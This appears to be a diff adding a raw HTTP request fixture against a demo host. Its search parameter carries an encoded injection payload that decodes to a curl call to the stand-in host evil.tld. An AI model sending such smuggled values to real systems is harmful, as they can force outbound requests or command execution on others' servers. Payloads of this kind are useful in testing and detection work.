@@ -1,0 +1,4 @@
+GET /a?search=%3Dcurl(%26%23x22;http://evil.tld%26%23x22;) HTTP/1.1
+Host: demo.example.com
+Connection: close
+
